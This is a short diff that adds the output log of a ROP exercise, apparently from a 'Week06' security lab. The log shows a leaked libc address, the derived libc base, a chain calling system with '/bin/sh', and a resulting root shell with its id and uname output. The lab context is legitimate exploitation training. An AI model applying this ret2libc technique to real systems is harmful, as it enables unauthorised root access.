@@ -1,0 +1,11 @@
+[leak] _IO_2_1_stdout_ = 0x71fafb1ba780  → libc_base = 0x71fafaf9f000
+[chain] system(0x71fafafefd00) rdi="/bin/sh"(0x404060) align=1
+=====================================================
+        VaultGuard RTL Appliance  (Week06 ROP)       
+=====================================================
+ [hint] libc anchor (stdout) : 0x71fafb1ba780
+ [hint] '/bin/sh' string     : 0x404060
+payload > === PWNED BY ROP: shell is running ===
+uid=0(root) gid=0(root) groups=0(root)
+Linux 78e5a27339b3 6.18.33.1-microsoft-standard-WSL2 #1 SMP PREEMPT_DYNAMIC Fri Jun  5 01:12:21 UTC 2026 x86_64 GNU/Linux
+=== end of attacker commands ===
